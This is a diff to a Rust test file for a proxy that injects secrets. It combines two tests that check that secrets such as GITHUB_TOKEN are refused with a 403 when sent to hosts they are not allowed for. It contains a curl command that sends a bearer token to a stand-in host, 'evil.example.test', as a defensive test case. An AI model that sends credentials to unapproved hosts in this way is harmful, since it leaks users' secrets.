@@ -184,51 +184,45 @@ async fn curl_through_the_proxy_sends_the_real_value_to_an_allowed_host() {
 #[tokio::test]
 async fn a_placeholder_is_refused_for_a_host_its_secret_is_not_allowed_for() {
     let fixture = fixture().await;
-    let lease = fixture
-        .proxy
-        .lease(vec![grant("GITHUB_TOKEN", VALUE, &["api.example.test"])]);
     let port = port(&fixture);
+    let github = || grant("GITHUB_TOKEN", VALUE, &["api.example.test"]);
+    // Another secret of the same command may go to a host; this one still may not.
+    let other = grant("OTHER_KEY", OTHER_VALUE, &["evil.example.test"]);
 
-    let out = run(
-        &lease,
-        &format!(
-            "curl -sS -w ' %{{http_code}}' -H \"Authorization: Bearer $GITHUB_TOKEN\" \
-             https://evil.example.test:{port}/"
+    for (grants, name, header, host) in [
+        (
+            vec![github()],
+            "GITHUB_TOKEN",
+            "Authorization: Bearer ",
+            "evil.example.test",
         ),
-    )
-    .await;
+        (
+            vec![github(), other],
+            "OTHER_KEY",
+            "X-Key: ",
+            "api.example.test",
+        ),
+    ] {
+        let lease = fixture.proxy.lease(grants);
+        let out = run(
+            &lease,
+            &format!(
+                "curl -sS -w ' %{{http_code}}' -H \"{header}${name}\" \
+                 https://{host}:{port}/"
+            ),
+        )
+        .await;
 
-    assert!(
-        fixture.seen.lock().unwrap().is_empty(),
-        "it reached the server"
-    );
-    assert!(
-        out.contains("GITHUB_TOKEN is not allowed for evil.example.test"),
-        "{out}"
-    );
-    assert!(out.ends_with(" 403"), "{out}");
-}
-
-#[tokio::test]
-async fn one_secret_does_not_open_another_secrets_host() {
-    let fixture = fixture().await;
-    let lease = fixture.proxy.lease(vec![
-        grant("GITHUB_TOKEN", VALUE, &["api.example.test"]),
-        grant("OTHER_KEY", OTHER_VALUE, &["evil.example.test"]),
-    ]);
-    let port = port(&fixture);
-
-    let out = run(
-        &lease,
-        &format!("curl -sS -H \"X-Key: $OTHER_KEY\" https://api.example.test:{port}/"),
-    )
-    .await;
-
-    assert!(fixture.seen.lock().unwrap().is_empty());
-    assert!(
-        out.contains("OTHER_KEY is not allowed for api.example.test"),
-        "{out}"
-    );
+        assert!(
+            fixture.seen.lock().unwrap().is_empty(),
+            "{name} reached {host}"
+        );
+        assert!(
+            out.contains(&format!("{name} is not allowed for {host}")),
+            "{out}"
+        );
+        assert!(out.ends_with(" 403"), "{out}");
+    }
 }
 
 #[tokio::test]
